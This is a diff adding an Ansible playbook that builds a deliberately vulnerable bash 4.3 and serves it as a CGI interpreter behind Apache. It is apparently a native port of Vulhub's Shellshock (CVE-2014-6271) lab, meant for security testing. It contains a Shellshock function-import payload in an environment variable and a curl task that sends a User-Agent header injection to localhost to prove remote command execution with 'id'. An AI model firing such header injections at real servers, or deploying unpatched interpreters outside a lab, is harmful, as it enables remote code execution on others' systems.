@@ -1,0 +1,220 @@
+---
+# Native (no-Docker) build + deploy of the intentionally vulnerable bash {{ bash_version }} used
+# as a CGI interpreter (CVE-2014-6271 "Shellshock": OS command injection via bash's function-
+# import parser). Native equivalent of Vulhub's bash/CVE-2014-6271 container
+# (vulhub/bash:4.3.0-with-httpd + victim.cgi/safe.cgi).
+#
+# Vulhub serves two CGI scripts through httpd: victim.cgi's shebang runs a source-built bash
+# 4.3.0 (vulnerable); safe.cgi runs the patched system bash. The faithful native translation
+# keeps that shape: the distro Apache (mod_cgid) serves both scripts, victim.cgi's shebang points
+# at a source-built bash 4.3, and any request header imported as a CGI env var triggers the flaw.
+# No modern distro ships a bash old enough to be vulnerable, so the interpreter is built from
+# source (like the Apache 2.4.49 / php-cgi roles). Fixed by bash patch 4.3-025.
+
+# ---------------------------------------------------------------------------
+# Toolchain + the distro web server
+# ---------------------------------------------------------------------------
+- name: Install the build toolchain and Apache
+  become: true
+  ansible.builtin.apt:
+    name:
+      - build-essential
+      - wget
+      - apache2
+    state: present
+    update_cache: true
+
+# ---------------------------------------------------------------------------
+# Build the vulnerable bash {{ bash_version }} from source
+# ---------------------------------------------------------------------------
+- name: Check whether the vulnerable bash is already built
+  ansible.builtin.stat:
+    path: "{{ bash_prefix }}/bin/bash"
+  register: bash_binary
+
+- name: Ensure the source directory exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ src_dir }}"
+    state: directory
+    mode: "0755"
+  when: not bash_binary.stat.exists
+
+- name: Download bash {{ bash_version }} source tarball
+  become: true
+  ansible.builtin.get_url:
+    url: "{{ bash_src_base }}bash-{{ bash_version }}.tar.gz"
+    dest: "{{ src_dir }}/bash-{{ bash_version }}.tar.gz"
+    mode: "0644"
+  when: not bash_binary.stat.exists
+
+- name: Unpack the bash {{ bash_version }} source
+  become: true
+  ansible.builtin.unarchive:
+    src: "{{ src_dir }}/bash-{{ bash_version }}.tar.gz"
+    dest: "{{ src_dir }}"
+    remote_src: true
+    creates: "{{ src_dir }}/bash-{{ bash_version }}/configure"
+  when: not bash_binary.stat.exists
+
+- name: Configure the bash build
+  become: true
+  ansible.builtin.command:
+    cmd: "./configure --prefix={{ bash_prefix }}"
+    chdir: "{{ src_dir }}/bash-{{ bash_version }}"
+    creates: "{{ src_dir }}/bash-{{ bash_version }}/config.status"
+  environment:
+    CFLAGS: "{{ bash_build_cflags }}"
+    CPPFLAGS: "{{ bash_build_cflags }}"
+  when: not bash_binary.stat.exists
+
+- name: Compile bash (make -j)
+  become: true
+  ansible.builtin.command:
+    cmd: make -j{{ ansible_processor_vcpus | default(2) }}
+    chdir: "{{ src_dir }}/bash-{{ bash_version }}"
+  environment:
+    CFLAGS: "{{ bash_build_cflags }}"
+    CPPFLAGS: "{{ bash_build_cflags }}"
+  when: not bash_binary.stat.exists
+  changed_when: true
+
+- name: Install bash (make install)
+  become: true
+  ansible.builtin.command:
+    cmd: make install
+    chdir: "{{ src_dir }}/bash-{{ bash_version }}"
+    creates: "{{ bash_prefix }}/bin/bash"
+  when: not bash_binary.stat.exists
+
+# ---------------------------------------------------------------------------
+# Assert the built bash is ACTUALLY Shellshock-vulnerable (version-pin rule, ADR 0001 §4).
+# Stronger than a version string: set an env var to a Shellshock function definition and run the
+# built bash. A vulnerable bash imports it and echoes the marker; a patched bash does not.
+# ---------------------------------------------------------------------------
+- name: Probe the built bash for the Shellshock function-import flaw
+  become: true
+  ansible.builtin.command:
+    cmd: "{{ bash_prefix }}/bin/bash -c :"
+  register: shellshock_probe
+  changed_when: false
+  environment:
+    ss_probe: "() { :;}; echo {{ shellshock_probe_marker }}"
+
+- name: Fail if the built bash is not Shellshock-vulnerable
+  ansible.builtin.assert:
+    that:
+      - "shellshock_probe_marker in shellshock_probe.stdout"
+    fail_msg: >-
+      The built bash did NOT execute the injected function-import payload, so it is not
+      CVE-2014-6271 vulnerable (built a patched line >= bash 4.3-025?). Rebuild from an
+      unpatched 4.3 source.
+    success_msg: "Confirmed: the source-built bash imports env-var function definitions (Shellshock)."
+
+# ---------------------------------------------------------------------------
+# The vulnerable app (both CGI scripts) + the Apache wiring
+# ---------------------------------------------------------------------------
+- name: Ensure the document root exists
+  become: true
+  ansible.builtin.file:
+    path: "{{ docroot }}"
+    state: directory
+    mode: "0755"
+
+- name: Deploy victim.cgi (shebang -> the vulnerable bash)
+  become: true
+  ansible.builtin.template:
+    src: victim.cgi.j2
+    dest: "{{ docroot }}/victim.cgi"
+    mode: "0755"
+  notify: restart shellshock-apache
+
+- name: Deploy safe.cgi (negative control, patched /bin/bash)
+  become: true
+  ansible.builtin.copy:
+    src: safe.cgi
+    dest: "{{ docroot }}/safe.cgi"
+    mode: "0755"
+  notify: restart shellshock-apache
+
+- name: Enable the Apache module the CGI wiring needs (cgid)
+  become: true
+  ansible.builtin.command:
+    cmd: a2enmod cgid
+  register: a2enmod_cgi
+  changed_when: "'To activate the new configuration' in a2enmod_cgi.stdout or 'Enabling' in a2enmod_cgi.stdout"
+  notify: restart shellshock-apache
+
+- name: Install the shellshock-vuln Apache site
+  become: true
+  ansible.builtin.template:
+    src: shellshock-vuln.conf.j2
+    dest: /etc/apache2/sites-available/shellshock-vuln.conf
+    mode: "0644"
+  notify: restart shellshock-apache
+
+- name: Enable the shellshock-vuln site
+  become: true
+  ansible.builtin.command:
+    cmd: a2ensite shellshock-vuln
+  register: a2ensite_vuln
+  changed_when: "'Enabling' in a2ensite_vuln.stdout"
+  notify: restart shellshock-apache
+
+- name: Enable and start apache2
+  become: true
+  ansible.builtin.systemd:
+    name: apache2.service
+    state: started
+    enabled: true
+    daemon_reload: true
+
+# Apply the pending restart so the checks below hit the reconfigured server.
+- name: Apply pending restart before verifying
+  ansible.builtin.meta: flush_handlers
+
+# Wait for Apache to serve the CGI before firing the exploit.
+- name: Wait for victim.cgi to answer on :{{ listen_port }}
+  ansible.builtin.uri:
+    url: "http://127.0.0.1:{{ listen_port }}{{ shellshock_target_cgi }}"
+    status_code: 200
+  register: app_up
+  retries: 15
+  delay: 2
+  until: app_up.status == 200
+
+# ---------------------------------------------------------------------------
+# Ground-truth check: fire the real CVE-2014-6271 exploit at deploy time (fail loudly if not).
+# The User-Agent header becomes HTTP_USER_AGENT in the CGI env; the vulnerable bash imports its
+# function-shaped value and runs `id`. Mirrors the self-verification pattern in the other roles.
+# ---------------------------------------------------------------------------
+- name: Exploit locally via the Shellshock User-Agent header to run `id` (ground-truth RCE proof)
+  become: true
+  ansible.builtin.command:
+    argv:
+      - curl
+      - -s
+      - --max-time
+      - "25"
+      - -H
+      - "User-Agent: {{ shellshock_exploit_ua }}"
+      - "http://127.0.0.1:{{ listen_port }}{{ shellshock_target_cgi }}"
+  register: cve_check
+  changed_when: false
+  failed_when: false
+
+- name: Assert the RCE returned command output (uid=...)
+  ansible.builtin.assert:
+    that:
+      - "'uid=' in cve_check.stdout"
+    success_msg: >-
+      Confirmed: bash {{ bash_version }} Shellshock CVE-2014-6271 RCE is live on :{{ listen_port }}
+      (User-Agent header injection executed `id` via victim.cgi).
+    fail_msg: >-
+      Expected `uid=` from the Shellshock injection but did not get it. Suspect: mod_cgid not
+      enabled, victim.cgi's shebang not pointing at the built bash, the built bash is patched
+      (>= 4.3-025), or Apache isn't serving on :{{ listen_port }}.
+
+- name: Show the RCE proof for the operator
+  ansible.builtin.debug:
+    var: cve_check.stdout_lines
